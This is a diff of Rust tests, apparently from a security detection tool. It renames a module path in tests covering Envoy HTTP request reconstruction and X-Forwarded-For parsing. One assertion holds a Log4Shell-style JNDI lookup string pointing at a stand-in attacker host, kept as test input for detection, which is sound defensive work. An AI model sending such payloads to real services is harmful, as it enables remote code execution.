@@ -3612,7 +3612,7 @@ mod tests {
         assert_eq!(ocsf["finding_info"]["attacks"][0]["tactic"]["name"], "initial_access");
 
         // Envoy HTTP reconstruction keeps attack-bearing boilerplate headers & deterministic XFF
-        let raw_envoy = crate::envoy_grpc::build_envoy_raw_http(
+        let raw_envoy = crate::envoy::build_envoy_raw_http(
             "GET",
             "/home",
             vec![
@@ -3624,11 +3624,11 @@ mod tests {
         assert!(raw_envoy.contains("${jndi:ldap://evil.test/x}"));
         assert!(!raw_envoy.contains("Accept: text/html"));
         assert_eq!(
-            crate::envoy_grpc::extract_xff_actor("1.1.1.1, 203.0.113.5", false).as_deref(),
+            crate::envoy::extract_xff_actor("1.1.1.1, 203.0.113.5", false).as_deref(),
             Some("203.0.113.5")
         );
         assert_eq!(
-            crate::envoy_grpc::extract_xff_actor("1.1.1.1, 203.0.113.5", true).as_deref(),
+            crate::envoy::extract_xff_actor("1.1.1.1, 203.0.113.5", true).as_deref(),
             Some("1.1.1.1")
         );
     }
